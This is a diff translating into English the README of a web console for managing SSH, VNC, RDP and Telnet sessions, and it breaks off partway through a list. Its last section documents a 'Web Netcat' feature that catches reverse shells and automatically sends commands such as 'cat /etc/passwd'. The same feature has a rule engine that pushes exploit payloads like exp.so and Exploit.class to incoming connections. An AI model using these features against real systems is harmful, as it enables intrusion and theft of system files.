@@ -1,33 +1,34 @@
-# 远程连接管理器（Remote Connect Manager）
+# Remote Connect Manager
+
+**English** | [简体中文](README.zh-CN.md)
 
 [![Docker Pulls](https://img.shields.io/docker/pulls/hktalent/remote-connect-manager)](https://hub.docker.com/r/hktalent/remote-connect-manager)
 [![Image Size](https://img.shields.io/docker/image-size/hktalent/remote-connect-manager/latest)](https://hub.docker.com/r/hktalent/remote-connect-manager/tags)
 [![License: MIT](https://img.shields.io/badge/license-MIT-blue.svg)](LICENSE)
 
-一个自托管的 Web 控制台，把分散的 SSH / VNC / RDP / Telnet 目标集中登记成卡片，点击卡片即可直接在浏览器里操作远程会话；每个卡片用该连接最后一次的界面截图作为背景，一眼就能看出每台机器当前的状态。
+A self-hosted web console that turns your scattered SSH / VNC / RDP / Telnet targets into cards: click a card and you are operating the remote session right inside the browser. Every card uses the last screenshot of that connection as its background, so you can tell at a glance what state each machine is in.
 
-![演示](img/demo.jpg)
+![Demo](img/demo.jpg)
 
-## 桌面版（macOS / Windows / Linux）
+## Desktop build (macOS / Windows / Linux)
 
-发布页（GitHub Releases）里除了命令行版，还提供**桌面版**：同一个程序加 `--desktop` 参数，
-只监听 `127.0.0.1` 的随机端口，启动后自动用应用窗口（Chrome/Edge `--app`）打开界面，双击即用。
+Besides the command-line build, the release page (GitHub Releases) also ships a **desktop build**: the same binary with `--desktop` listens only on a random `127.0.0.1` port and automatically opens the UI in an application window (Chrome/Edge `--app`). Double-click and go.
 
-| 平台 | 文件 |
+| Platform | File |
 | --- | --- |
-| macOS Apple Silicon | `remote-connect-manager-desktop_<版本>_darwin_arm64.app.zip` |
-| macOS Intel | `remote-connect-manager-desktop_<版本>_darwin_amd64.app.zip` |
-| Windows x86_64 | `remote-connect-manager-desktop_<版本>_windows_amd64.zip` |
-| Linux x86_64 / arm64 | `remote-connect-manager-desktop_<版本>_linux_{amd64,arm64}.tar.gz` |
+| macOS Apple Silicon | `remote-connect-manager-desktop_<version>_darwin_arm64.app.zip` |
+| macOS Intel | `remote-connect-manager-desktop_<version>_darwin_amd64.app.zip` |
+| Windows x86_64 | `remote-connect-manager-desktop_<version>_windows_amd64.zip` |
+| Linux x86_64 / arm64 | `remote-connect-manager-desktop_<version>_linux_{amd64,arm64}.tar.gz` |
 
-- macOS 是**未签名**的 `.app`（没有 Apple 开发者证书）：首次右键「打开」，或 `xattr -dr com.apple.quarantine RemoteConnectManager.app`。
-- 数据目录：桌面版默认用用户配置目录（macOS `~/Library/Application Support/remote-connect-manager`、Windows `%APPDATA%\remote-connect-manager`、Linux `~/.config/remote-connect-manager`），可用 `RCM_DATA_DIR` 覆盖；日志写到 `<数据目录>/desktop.log`（Windows 版是无控制台 exe，日志只能看这个文件）。
-- 源码运行：`go build -o rcm . && ./rcm --desktop`；`RCM_NO_OPEN=1` 只起服务不开窗口（CI / 无图形环境）。
-- **命令行模式与 Docker 完全保留**：不带 `--desktop` 就是原来的服务程序（默认 `:8080`，`PORT` 可改），Dockerfile / docker-compose 用法不变。
+- The macOS `.app` is **unsigned** (no Apple Developer certificate): right-click → Open the first time, or run `xattr -dr com.apple.quarantine RemoteConnectManager.app`.
+- Data directory: the desktop build uses the per-user config directory by default (macOS `~/Library/Application Support/remote-connect-manager`, Windows `%APPDATA%\remote-connect-manager`, Linux `~/.config/remote-connect-manager`); override it with `RCM_DATA_DIR`. Logs go to `<data dir>/desktop.log` (the Windows build is a console-less exe, so this file is the only place to look).
+- Running from source: `go build -o rcm . && ./rcm --desktop`; `RCM_NO_OPEN=1` starts the service without opening a window (CI / headless environments).
+- **The command-line mode and Docker are fully preserved**: without `--desktop` it is exactly the original server (`:8080` by default, changeable via `PORT`), and Dockerfile / docker-compose usage is unchanged.
 
-## 快速开始（Docker）
+## Quick start (Docker)
 
-镜像已发布在 Docker Hub（`linux/amd64`，`latest` / `20261118` 两个 tag，同一 digest `sha256:6a7c9611…`），一条命令拉起（RDP / Telnet 另需 `guacd`，见「Docker 构建」）：
+The image is published on Docker Hub (`linux/amd64`, tags `latest` / `20261118`, same digest `sha256:6a7c9611…`). One command is enough to run it (RDP / Telnet additionally need `guacd`, see "Docker build"):
 
 ```bash
 docker run -d --name remote-connect-manager \
@@ -38,160 +39,160 @@ docker run -d --name remote-connect-manager \
   hktalent/remote-connect-manager:latest
 ```
 
-打开 <http://localhost:8088> 即用；配置、密钥、截图与 Web Netcat 载荷都落在挂载的 `./data`。
+Open <http://localhost:8088> and you are set. Configuration, keys, screenshots and Web Netcat payloads all live in the mounted `./data`.
 
-## 项目介绍
+## What this project is
 
-日常要维护多台 Kali / Linux / Windows 主机时，配置散落在各个客户端里，每次都要重新翻 IP、端口、密钥。这个项目把「配置登记 + 一键连接 + 界面留影」做成一个页面：
+When you maintain a handful of Kali / Linux / Windows machines, configuration ends up scattered across clients and you keep re-looking-up IPs, ports and keys. This project turns "register the config + one-click connect + remember the screen" into a single page:
 
-- 后端 Go（Gin + gorilla/websocket），用 `golang.org/x/crypto/ssh` 直连 SSH，用 noVNC 协议代理 VNC，用 Guacamole 协议经 `guacd` 连接 RDP 与 Telnet。
-- 前端纯静态（xterm.js / noVNC / guacamole-common-js），全部依赖本地化到 `web/vendor/`，通过 `embed.FS` 打进二进制，离线可用。
-- 配置与密钥以 JSON 形式落盘到 `data/`，截图存 `data/screenshots/`，直接挂载卷即可迁移备份。
-- 一份代码三种用法：**桌面版**（`--desktop`，自动开应用窗口）、**命令行/服务模式**（默认 `:8080`）、**Docker**（`docker-compose.yml`）。
+- Backend in Go (Gin + gorilla/websocket): SSH over `golang.org/x/crypto/ssh`, VNC proxied through the noVNC protocol, RDP and Telnet through the Guacamole protocol via `guacd`.
+- Frontend is pure static (xterm.js / noVNC / guacamole-common-js); every dependency is vendored into `web/vendor/` and embedded into the binary with `embed.FS`, so it works offline.
+- Configuration and keys are stored as JSON under `data/`, screenshots under `data/screenshots/` — mount a volume and your backup is done.
+- One codebase, three ways to run it: **desktop build** (`--desktop`, opens an app window), **command-line / server mode** (default `:8080`), and **Docker** (`docker-compose.yml`).
 
-## 功能介绍
+## Features
 
-### 连接管理
+### Connection management
 
-- SSH / VNC / RDP / Telnet 四种类型统一登记：名称、主机、端口、用户名、分辨率、认证方式。
-- 卡片网格展示；有截图时用最后界面图作背景，没有截图时显示类型图标。
-- 卡片右上角提供「编辑配置」「删除」；点击卡片打开会话窗口。
-- 会话中的连接卡片会高亮并标注「运行中」，用来区分正在使用的连接。
+- SSH / VNC / RDP / Telnet are registered uniformly: name, host, port, username, resolution, authentication method.
+- Card grid layout; when a screenshot exists it is used as the card background, otherwise a type icon is shown.
+- Each card offers "edit configuration" and "delete" at the top-right; clicking the card opens the session window.
+- Connections that are in use are highlighted and tagged "running", so you can tell which ones are active.
 
-### SSH 会话
+### SSH sessions
 
-- 支持密钥登录与密码登录；密钥登录时可选择密钥库中的任意私钥。
-- 自动扫描 `~/.ssh`：`id_rsa`、`id_rsa.pub`、`authorized_keys` 等文件在启动时自动导入密钥库，同名同内容跳过，同名不同内容自动加哈希后缀，避免覆盖。
-- 交互式终端（xterm.js + PTY），窗口大小变化会把 `cols/rows` 同步给远端，`vim`、`htop`、`tmux` 都能正常使用。
-- **终端自适应**：用 `ResizeObserver` 监听会话容器，浏览器窗口缩放、全屏切换、布局变化时自动重排并同步 PTY 行列数，不会出现内容溢出或留白。
-- **系统剪贴板粘贴**：在会话里直接按 `Cmd+V`（macOS）/ `Ctrl+V`（Windows、Linux）即可粘贴，无需右键菜单；终端用 bracketed paste，`vim` 等全屏程序也不会错位。
-- **终端复制**：用鼠标选中文本后按 `Cmd+C`（macOS）/ `Ctrl+Shift+C`（Windows、Linux）即可写入系统剪贴板；`Ctrl+C` 仍保留为发送 SIGINT。canvas 渲染的选区不是 DOM 选区，浏览器原生复制无法直接取到，所以由前端接管。VNC / RDP / Telnet 没有可选中的文本层，需要在远端桌面里复制，文本经剪贴板通道自动写回本地。
+- Key-based and password-based login; with key auth you can pick any private key from the key store.
+- Automatic `~/.ssh` scan: `id_rsa`, `id_rsa.pub`, `authorized_keys` and similar files are imported into the key store at startup. Same name + same content is skipped; same name + different content gets a hash suffix instead of overwriting.
+- Interactive terminal (xterm.js + PTY); window resizes sync `cols/rows` to the remote side, so `vim`, `htop` and `tmux` all work.
+- **Terminal auto-fit**: a `ResizeObserver` watches the session container, so browser resizing, fullscreen toggling and layout changes automatically re-layout and sync the PTY size — no overflow, no blank areas.
+- **System clipboard paste**: just press `Cmd+V` (macOS) / `Ctrl+V` (Windows, Linux) inside the session — no context menu. The terminal uses bracketed paste, so full-screen programs like `vim` stay aligned.
+- **Terminal copy**: select text with the mouse and press `Cmd+C` (macOS) / `Ctrl+Shift+C` (Windows, Linux) to write it to the system clipboard; `Ctrl+C` still sends SIGINT. Canvas-rendered selection is not a DOM selection, so the browser's native copy cannot grab it — the frontend handles it. VNC / RDP / Telnet have no selectable text layer; copy inside the remote desktop and the text is written back to the local clipboard through the clipboard channel.
 
-### 连接状态与重连
+### Connection status and reconnect
 
-- 会话头部有状态灯：**连接中…**（黄，脉动）→ **已连接**（绿）→ **已断开**（红）。绿灯以**收到远端第一个字节**为准（WebSocket 打开不算连上），SSH 认证失败会直接红灯并打印 `[连接失败] 原因`；12 秒收不到任何输出会提示 `[连接超时]`，不会出现"绿灯但一片空白"。
-- **快捷键**：`Ctrl+X` 关闭当前会话；`Ctrl+R` 对当前 SSH 会话执行重连（**已连接时不会抢**，Ctrl+R 仍然是 shell 的 `reverse-i-search`；浏览器刷新也一并被拦掉，不会误刷新页面）。
-- 断开后终端内会打印 `[连接已断开，点 ↻ 重连]`，同时工具栏出现 **↻** 重连按钮，点一下即用原配置重建 SSH 会话与 WebSocket，终端缓冲保留、命令历史照旧。
-- **目录跟踪与还原**，三个来源依次校准（只有前两个是权威来源）：
-  1. **提示符**里的路径——zsh/Kali 的两行提示符 `┌──(root)-[/home/kali]` + 下一行 `└─#`（换行、颜色控制符都能跨过）、`[~/work]$`（`~` 会按登录用户名展开成真实路径），bash 的 `user@host:/home/kali#`，以及精简 shell（alpine ash / busybox）的 `host:/etc#`（ANSI 颜色先剥离）；
-  2. **`pwd` 的输出**——你敲 `pwd` 回车后，下一行绝对路径直接作为当前目录（比解析 `cd` 更可信）；
-  3. **输入里的 `cd` 跟踪**——纯本地路径运算，只用于 SFTP 面板定位，不写「最后目录」。
-  权威来源会把目录写进「最后已知目录」并落盘 `data/cwd.json`（断开、容器重启都还在），另存一份供 SFTP 面板定位用。
-- **下次登录 / ↻ 重连自动回到上次目录**：shell 一吐出提示符（或输出静默 120ms、最迟 1.5s）后端就以**普通输入**的方式执行一条 `cd '<目录>'`（实测从 WebSocket 建立到命令发出约 70ms），只发这一条、只发一次，不做存在性探测、不清屏、不拼接其它命令。因此终端里只会看到这一条 `cd`（这是你要求的"推送执行"）；目录不存在时 shell 自己报错并停在 `$HOME`。
-- 登录过程**不执行任何远端探测命令**：家目录起点按用户名本地推断（`root` → `/root`，其它 → `/home/<user>`），不再 `printf "$HOME"`、也不再 `cd && pwd` 校验。
-- **空闲不断线**：后端每 15s 发一次 SSH `keepalive@openssh.com`（单次失败只记日志、**连续 3 次**（约 45s）才判定链路死亡），WebSocket 每 15s 同时发 Ping 控制帧和**空数据帧**（空帧是为了让 nginx 之类反向代理的 idle timeout 不会按"无数据"掐断，默认 60s 就会掐）。实测空闲 **7 分钟**连接不掉。
-- 断开原因会写进服务端日志，便于定位：`docker logs remote-connect-manager | grep "[ssh"` 可看到 `会话结束 用时=… 原因=keepalive 连续失败 / 远端输出结束 / websocket 读失败 …`。
+- A status light in the session header: **connecting…** (yellow, pulsing) → **connected** (green) → **disconnected** (red). Green means **the first byte from the remote side has arrived** (a WebSocket being open does not count); an SSH authentication failure turns it red immediately and prints `[connection failed] reason`; 12 seconds without any output shows `[connection timeout]`, so you never get "green light but a blank screen".
+- **Shortcuts**: `Ctrl+X` closes the current session; `Ctrl+R` reconnects the current SSH session (**it does not hijack** when already connected — `Ctrl+R` stays the shell's `reverse-i-search`; browser reload is also intercepted so you cannot refresh the page by accident).
+- After a disconnect the terminal prints `[connection closed, click ↻ to reconnect]` and a **↻** button appears in the toolbar; one click rebuilds the SSH session and the WebSocket with the original config, keeping the terminal buffer and command history.
+- **Directory tracking and restore**, calibrated from three sources in order (only the first two are authoritative):
+  1. **The path in the prompt** — zsh/Kali's two-line prompt `┌──(root)-[/home/kali]` + `└─#` (newlines and color escapes are skipped), `[~/work]$` (`~` is expanded with the login user's home), bash's `user@host:/home/kali#`, and the minimal shells (alpine ash / busybox) `host:/etc#` (ANSI colors stripped first);
+  2. **The output of `pwd`** — after you press Enter on `pwd`, the absolute path on the next line becomes the current directory (more trustworthy than parsing `cd`);
+  3. **`cd` tracking from input** — pure local path arithmetic, used only to position the SFTP panel, never written as "last directory".
+  The authoritative sources write the directory into "last known directory" and persist it to `data/cwd.json` (it survives disconnects and container restarts), plus a second copy for the SFTP panel.
+- **Next login / ↻ reconnect returns to the previous directory**: as soon as the shell emits a prompt (or output is silent for 120 ms, at most 1.5 s), the backend executes one `cd '<directory>'` as **ordinary input** (measured ~70 ms from WebSocket establishment to the command being sent). It sends exactly one command, exactly once: no existence probing, no screen clearing, no command chaining. So the terminal shows nothing but that single `cd` (this is the "push execution" you asked for); if the directory no longer exists the shell itself reports an error and stays in `$HOME`.
+- The login process **executes no remote probing commands**: the home directory seed is inferred locally from the username (`root` → `/root`, others → `/home/<user>`); there is no `printf "$HOME"` and no `cd && pwd` validation.
+- **No idle disconnects**: the backend sends an SSH `keepalive@openssh.com` every 15 s (a single failure is only logged; **3 consecutive** failures, ~45 s, declare the link dead), and the WebSocket sends both a Ping control frame and an **empty data frame** every 15 s (the empty frame keeps reverse proxies such as nginx from treating the connection as idle — by default they cut it at 60 s). Measured: an idle session stays connected for **7 minutes**.
+- The disconnect reason is written to the server log for troubleshooting: `docker logs remote-connect-manager | grep "[ssh"` shows `session ended duration=… reason=keepalive failed 3 times / remote output closed / websocket read failed …`.
 
-### SFTP 文件管理与端口转发
+### SFTP file management and port forwarding
 
-- **SFTP 文件管理**：SSH 会话工具栏点「🗂」打开面板，可浏览目录、进上级、直接输入路径跳转、下载文件、上传文件、新建目录、删除文件/目录。后端复用同一套密钥/密码认证，按需建立独立 SFTP 连接，用完即断。
-- **打开即对齐 shell 的 pwd**：面板启动时先取该会话的当前目录——优先从**提示符**里的路径读取（如 zsh 的 `┌──(root)-[/home/kali]└─#`、`[~/work]$`，ANSI 颜色已剥离），其次用对输入里 `cd` 的跟踪结果；面板打开时**不再**为校验目录去远端执行 `cd && pwd`（少一次远端命令、也避免把半截路径回退成父目录）。
-- **打开即定位到当前目录（对齐 `pwd`）**：面板打开时会向后端取该 SSH 会话的 shell 当前目录——后端从终端输入里解析 `cd`（支持 `cd`、`cd ~/x`、`cd -`、相对路径、引号、`&&`/`;` 串联，忽略方向键等 ESC 序列），再由远端执行 `cd <目录> && pwd` 校验成真实路径，**显示的就是 `pwd` 的输出**（符号链接保留你看到的写法）。目录已被删除时自动回退到最近存在的父目录；还没有会话记录（如 `tmux` 里切过目录）时回落到 `$HOME`。
-- **命令历史面板**：SSH 会话头部点「🕘」打开，自动记录你在终端里执行过的命令（记录以回车时终端里实际显示的那一行为准，所以 Tab 补全、方向键回放的命令也是完整命令；行尾反斜杠续行、引号未闭合的多行命令会合并成一条完整命令，面板里以「多行」标记 + `⏎` 展示，单击填入的是带换行的原文）（**相同的命令只保留一份**，再次执行时移到最前，方便点击复用；默认保留最近 200 条，面板顶部可改成 10–2000），按连接分开存在浏览器 localStorage。单击某条把命令**填入**终端（不执行），`Shift+单击` 直接执行；支持单条 ✕ 删除、勾选后「删除选中(n)」批量删除、一键清空。批量删除同样是**异步摘行、不整表重绘**，无闪烁。
-- **批量选择与删除**：每行行首复选框 + 表头全选（支持半选态），选中后工具栏出现「删除选中 (n)」，一次删除多个文件/目录；目录按递归删除（非空目录也能一次删掉）。
-- **异步删除、界面不闪烁**：删除采用异步提交，成功后只把对应行从列表里摘掉，**不整表重绘**，因此没有闪烁、滚动位置和当前路径都不变，空目录时才切到「空目录」提示；批量里个别项失败不影响其余项，失败行标红、悬停文件名可看失败原因。
-- **SSH 端口转发**：SSH 会话工具栏点「⇄」，弹窗内先选方向：
-  - **正向（本地转发，等价 `ssh -L`）**：在**你本机/容器**开一个端口，流量经 SSH 送到**跳板机侧**的目标。例：目标 `127.0.0.1:3306`（MySQL）→ 宿主机访问 `localhost:20000` 即连到远端 MySQL。
-    `ssh -L 20000:127.0.0.1:3306 user@跳板机`
-  - **反向（远端转发，等价 `ssh -R`）**：在**跳板机**上开一个端口，流量经 SSH 回到**你本机/容器**的服务。例：远端监听 `8080`、本机目标 `127.0.0.1:3000` → 在跳板机上访问 `localhost:8080` 即到你本机 3000 端口。
-    `ssh -R 8080:127.0.0.1:3000 user@跳板机`
-  - 反向的远端端口由你指定；需要远端 sshd `AllowTcpForwarding yes`，若要让跳板机之外的机器访问还需 `GatewayPorts yes` 且监听地址填 `0.0.0.0`。
-- 路由：`POST /api/tunnels`（`{connection_id, mode:"local"|"remote", remote_host, remote_port}` 或 `{..., listen_host, listen_port, local_host, local_port}`）、`GET /api/tunnels`、`DELETE /api/tunnels/:id`。
-- 正向的本地端口取自 `TUNNEL_PORT_BASE`~`TUNNEL_PORT_MAX`（默认 20000-20010），Docker 已把该区间映射到宿主机，因此在宿主机用 `localhost:20000` 即可访问远端内网服务（MySQL、Redis、内部 Web 等）。
-- 隧道随进程生命周期存在，重启应用后需重新创建；连接断开时会自动释放端口。
-- **粘贴 / 拖拽上传（仅 SSH）**：把文件或文件夹从 Finder / 资源管理器拖进 SSH 会话窗口，或复制后在会话里按 `Cmd+V` / `Ctrl+V`，文件会直接落到远端当前目录，右下角浮层显示逐个上传的进度、成功数与失败原因。
-  - 目标目录：文件面板（「🗂」）打开时用它的当前目录，否则用该账号的 home（`pwd` 语义，即 SFTP 的初始目录）。
-  - 文件夹会递归上传并自动创建子目录；同名文件直接覆盖。
-  - 粘贴优先判断剪贴板里是否有文件，有文件就上传、不当作文本粘贴；拖拽遮罩只在真正携带文件时出现。
-  - 浏览器兼容性：拖拽在 Chrome / Edge / Safari 上支持文件与文件夹；Firefox 能拖文件但不支持文件夹（`webkitGetAsEntry` 缺失）；Chrome 对「Finder 里直接复制文件再粘贴」支持不稳定，推荐用拖拽。
-  - VNC / RDP / Telnet 没有文件通道，在会话里粘贴文件会提示改用 SSH 或共享盘。
-- **拖出下载**：文件面板里的文件名可直接拖到桌面或 Finder / 资源管理器中的文件夹，松手即落成文件。依赖浏览器的 `DownloadURL`，Chrome / Edge 支持，Safari / Firefox 不支持。
-- **同步到本地目录**：点「同步到本地」，选一个本地文件夹，当前远端目录会递归写入其下的同名子目录（保留目录层级与空目录），右下角浮层显示进度与失败项，关闭浮层即取消。基于 File System Access API，仅 Chrome / Edge 可用（需 HTTPS 或 localhost），目录只写一次、不建立持续同步关系。
+- **SFTP file management**: click "🗂" in the SSH session toolbar to open the panel — browse directories, go to parent, jump by typing a path, download files, upload files, create directories, delete files/directories. The backend reuses the same key/password authentication and opens an independent SFTP connection on demand, closing it when done.
+- **Opens aligned to the shell's pwd**: when the panel starts it first asks for the session's current directory — preferably read from the **prompt** (e.g. zsh's `┌──(root)-[/home/kali]└─#`, `[~/work]$`, ANSI colors already stripped), then from the tracked `cd` input; opening the panel **no longer** runs `cd && pwd` on the remote to validate the path (one less remote command, and no half-typed path falling back to its parent).
+- **Opens in the current directory (aligned with `pwd`)**: the panel asks the backend for that SSH session's shell current directory — the backend parses `cd` from the terminal input (supports `cd`, `cd ~/x`, `cd -`, relative paths, quotes, `&&`/`;` chaining, ignoring ESC sequences from arrow keys) and lets the remote validate it with `cd <dir> && pwd`, so **what you see is the output of `pwd`** (symlinks keep the form you typed). If the directory has been deleted it falls back to the nearest existing parent; when there is no session record yet (e.g. you switched directories inside `tmux`) it falls back to `$HOME`.
+- **Command history panel**: click "🕘" in the SSH session header — it records the commands you executed in the terminal (a record is the line actually rendered in the terminal when Enter was pressed, so Tab-completed and arrow-key-replayed commands are stored complete; trailing-backslash continuations and multi-line commands with unclosed quotes are merged into one entry, shown with a "multi-line" badge and `⏎`, and clicking inserts the original text with line breaks) (**identical commands are kept once**, re-executing moves them to the top for easy reuse; the last 200 are kept by default and the panel header lets you choose 10–2000), stored per connection in browser localStorage. Clicking an entry **fills** the terminal (without executing), `Shift+click` executes; per-entry ✕ delete, checkbox + "delete selected (n)" batch delete, and clear-all are supported. Batch delete also **removes rows asynchronously without repainting the whole table**, so there is no flicker.
+- **Batch selection and deletion**: a checkbox at the start of each row plus a header select-all (with indeterminate state); once selected, "delete selected (n)" appears in the toolbar and removes several files/directories at once; directories are deleted recursively (non-empty ones included).
+- **Asynchronous delete without flicker**: deletions are submitted asynchronously; on success only the affected row is removed from the list, **without repainting the table**, so there is no flicker and scroll position plus current path are preserved; the "empty directory" notice only appears when nothing is left. A single failure in a batch does not affect the others — failed rows turn red and hovering the filename shows the reason.
+- **SSH port forwarding**: click "⇄" in the SSH session toolbar and pick a direction:
+  - **Local forwarding (equivalent to `ssh -L`)**: open a port on **your machine/container** and traffic travels over SSH to the target on the **jump host side**. Example: target `127.0.0.1:3306` (MySQL) → visiting `localhost:20000` on the host reaches the remote MySQL.
+    `ssh -L 20000:127.0.0.1:3306 user@jump-host`
+  - **Remote forwarding (equivalent to `ssh -R`)**: open a port on the **jump host** and traffic travels back over SSH to a service on **your machine/container**. Example: remote listen `8080`, local target `127.0.0.1:3000` → visiting `localhost:8080` on the jump host reaches port 3000 on your machine.
+    `ssh -R 8080:127.0.0.1:3000 user@jump-host`
+  - For remote forwarding you choose the remote port; the remote sshd needs `AllowTcpForwarding yes`, and to let machines other than the jump host reach it you also need `GatewayPorts yes` with the listen address set to `0.0.0.0`.
+- Routes: `POST /api/tunnels` (`{connection_id, mode:"local"|"remote", remote_host, remote_port}` or `{..., listen_host, listen_port, local_host, local_port}`), `GET /api/tunnels`, `DELETE /api/tunnels/:id`.
+- Local ports for forwarding are taken from `TUNNEL_PORT_BASE`–`TUNNEL_PORT_MAX` (default 20000-20010); Docker already maps that range to the host, so `localhost:20000` on the host reaches remote internal services (MySQL, Redis, internal web, …).
+- Tunnels live as long as the process; after an application restart they must be created again. Ports are released automatically when the connection drops.
+- **Paste / drag-and-drop upload (SSH only)**: drag a file or folder from Finder / Explorer into the SSH session window, or copy it and press `Cmd+V` / `Ctrl+V` in the session — the file lands directly in the remote current directory, with a bottom-right overlay showing per-file progress, success count and failure reasons.
+  - Target directory: the current directory of the file panel ("🗂") when it is open, otherwise the account's home (`pwd` semantics, i.e. the SFTP initial directory).
+  - Folders are uploaded recursively with subdirectories created automatically; same-name files are overwritten.
+  - Paste first checks whether the clipboard holds files; if so it uploads instead of pasting text. The drag overlay only appears when files are actually carried.
+  - Browser compatibility: drag-and-drop supports files and folders in Chrome / Edge / Safari; Firefox can drag files but not folders (no `webkitGetAsEntry`); Chrome is unreliable for "copy a file in Finder then paste", so drag-and-drop is recommended.
+  - VNC / RDP / Telnet have no file channel; pasting files in those sessions suggests using SSH or the shared drive instead.
+- **Drag out to download**: files in the file panel can be dragged to the desktop or a folder in Finder / Explorer and are saved on release. This relies on the browser's `DownloadURL`; supported in Chrome / Edge, not in Safari / Firefox.
+- **Sync to a local directory**: click "sync to local", pick a local folder, and the current remote directory is written recursively into a same-named subdirectory (preserving hierarchy and empty directories); a bottom-right overlay shows progress and failures, closing it cancels. Built on the File System Access API, so Chrome / Edge only (requires HTTPS or localhost). The directory is written once; no continuous sync relationship is created.
 
-### 文件与剪贴板能力对比
+### File and clipboard capability matrix
 
-| 能力 | SSH | RDP | VNC | Telnet |
+| Capability | SSH | RDP | VNC | Telnet |
 | --- | --- | --- | --- | --- |
-| 上传 | 拖拽 / 粘贴 / 「🗂」面板上传 | 「⇪」写入共享盘 | 无 | 无 |
-| 下载 | 面板下载、拖出到桌面、同步到本地 | 共享盘面板下载、拖出、同步到本地 | 无 | 无 |
-| 复制文本到本地 | 选中后 `Cmd+C` / `Ctrl+Shift+C` | 远端桌面内复制后自动写回 | 远端桌面内复制后自动写回 | 同 RDP |
-| 本地文本粘贴到远端 | `Cmd+V` / `Ctrl+V` | 同左 | 同左 | 同左 |
+| Upload | drag & drop / paste / "🗂" panel upload | "⇪" writes to the shared drive | none | none |
+| Download | panel download, drag out to desktop, sync to local | shared drive panel download, drag out, sync to local | none | none |
+| Copy text to local | select then `Cmd+C` / `Ctrl+Shift+C` | copy inside the remote desktop, written back automatically | copy inside the remote desktop, written back automatically | same as RDP |
+| Paste local text to remote | `Cmd+V` / `Ctrl+V` | same | same | same |
 
-> 浏览器不允许网页把任意文件 / 文件夹写入系统剪贴板，所以「在远端复制文件，再到本地 Finder / 资源管理器粘贴」在 Web 端无法实现；等价做法是文件面板的「拖出下载」和「同步到本地」。
+> Browsers do not allow a page to write arbitrary files / folders into the system clipboard, so "copy a file on the remote side, then paste it in the local Finder / Explorer" is impossible on the web. The equivalents are "drag out to download" and "sync to local" in the file panel.
 
-### 密钥管理
+### Key management
 
-- 密钥列表：名称、来源（哪个 `~/.ssh` 文件）、创建时间、公钥内容。
-- 生成新密钥、导入密钥、重新扫描 `~/.ssh`、一键复制公钥。
-- 密钥可编辑：改名称、改私钥正文、改公钥；改名会同步更新所有引用该密钥的连接配置，改正文会校验是否是合法私钥。
-- 识别加密私钥（带 passphrase）：列表标记「（加密）」，连接时在密码栏填入口令即可。
+- Key list: name, source (which `~/.ssh` file), creation time, public key content.
+- Generate a new key, import a key, rescan `~/.ssh`, one-click copy of the public key.
+- Keys are editable: rename, change the private key body, change the public key. Renaming updates every connection that references the key; changing the body validates that it is a legitimate private key.
+- Encrypted private keys (with a passphrase) are detected: the list marks them "(encrypted)", and you enter the passphrase in the password field when connecting.
 
-### Web Netcat（端口监听 / 反弹 Shell / 特征应答）
+### Web Netcat (port listeners / reverse shells / signature-based responses)
 
-浏览器里直接管理一组 TCP 监听端口：把接入的连接当成反弹 shell 终端操作，或按「请求特征 → payload」规则自动应答 Exp。
+Manage a set of TCP listeners right in the browser: treat incoming connections as reverse-shell terminals, or answer with an Exp payload automatically based on "request signature → payload" rules.
 
-- **入口**：三种方式都能建监听 —— ①顶栏「+ 新建连接」把类型选成「Netcat 监听（Web Netcat）」，直接在弹窗里配监听端口、模式、自动命令集和规则；②顶栏「网络监听」弹窗里点「+ 新建监听」（高级参数更全）；③监听保存后会像其它连接一样出现在卡片区，卡片右侧可直接启停 / 编辑 / 删除，点卡片进监听详情和会话终端。
-- **监听管理**：任意端口、任意模式，支持新建 / 编辑 / 启停 / 删除；配置持久化在 `data/netcat.json`，勾选「保存后立即启动」的监听在服务重启时会自动恢复。同一端口不允许被两个监听占用，绑定失败会在界面上显示原因。
-- **浏览器终端**：每个接入连接都是一条会话，点「终端」即在网页里用 xterm 操作；进入时先回放该会话此前的输出（最长 512 KB），之后实时双向透传。终端下方还提供命令输入框，按回车即下发（无 WebSocket 时走 REST `exec`）。断开会话会立即关闭 TCP 连接。
-- **自动命令集**（`shell` 模式）：连接建立后按配置自动下发命令，每行一条：
-  - `id` —— 立即发送；
-  - `uname -a | 300` —— 等 300 ms 再发；
-  - `cat /etc/passwd @ \$` —— 等输出命中正则 `\$` 后再发（默认最多等 10 s）。
-  - 命令会自动补换行；每条下发都会写进事件流水，便于复盘。
-- **规则引擎（核心）**：一个监听可同时挂多条规则，任意一条命中即推送对应 payload：
-  - 匹配方式：`contains`（子串，默认）、`prefix`（连接开头）、`suffix`、`regex`（正则）、`hex`（十六进制字节，如 `00 01 02`）；
-  - 匹配窗口默认 4 KB，**跨 TCP 分片也能命中**（如先发 `exp.` 再发 `so`）；命中后清空窗口，同一段数据不会重复触发，新数据仍可再次命中；
-  - 载荷来源：`text`、`base64`、`file`（引用 `data/netcat-payloads/` 下的文件，如 `exp.so`、`Exploit.class`、`gadget.jar`）；
-  - 发送包装：原样发送，或 `bulk`（Redis 协议 `$<len>\r\n...\r\n`，用于下发模块 / RDB）；
-  - 每连接命中次数上限、命中后延迟发送、发送完成是否主动断开，都可单独配置；
-  - 所有命中与推送都记录在「事件」页签（时间、来源 IP、命中的规则、发送字节数）。
-- **服务类型内置应答**（规则之外再叠加协议层应答，两者可同时生效）：
+- **Entry points**: three ways to create a listener — ① the toolbar's "+ new connection" with type "Netcat listener (Web Netcat)", configuring listen port, mode, auto command set and rules in the dialog; ② "+ new listener" inside the toolbar's "network listeners" dialog (with the full set of advanced parameters); ③ after saving, a listener appears in the card area like any other connection, with start/stop / edit / delete on the card and a click-through to listener details and the session terminal.
+- **Listener management**: any port, any mode; create / edit / start / stop / delete. Configuration persists in `data/netcat.json`; listeners with "start immediately after saving" are restored automatically when the service restarts. Two listeners cannot share a port, and a bind failure shows the reason in the UI.
+- **Browser terminal**: every incoming connection is a session; click "terminal" to operate it in the page with xterm. On entry it replays that session's earlier output (up to 512 KB), then streams bidirectionally in real time. Below the terminal there is a command input box that sends on Enter (falling back to REST `exec` when the WebSocket is unavailable). Closing a session closes the TCP connection immediately.
+- **Auto command set** (`shell` mode): commands are sent automatically after the connection is established, one per line:
+  - `id` — send immediately;
+  - `uname -a | 300` — wait 300 ms before sending;
+  - `cat /etc/passwd @ \$` — wait until the output matches the regex `\$` before sending (10 s maximum by default).
+  - Newlines are appended automatically; every send is written to the event stream for later review.
+- **Rule engine (the core)**: one listener can carry any number of rules; whichever matches first pushes its payload:
+  - Match types: `contains` (substring, default), `prefix` (start of the connection), `suffix`, `regex`, `hex` (hex bytes such as `00 01 02`);
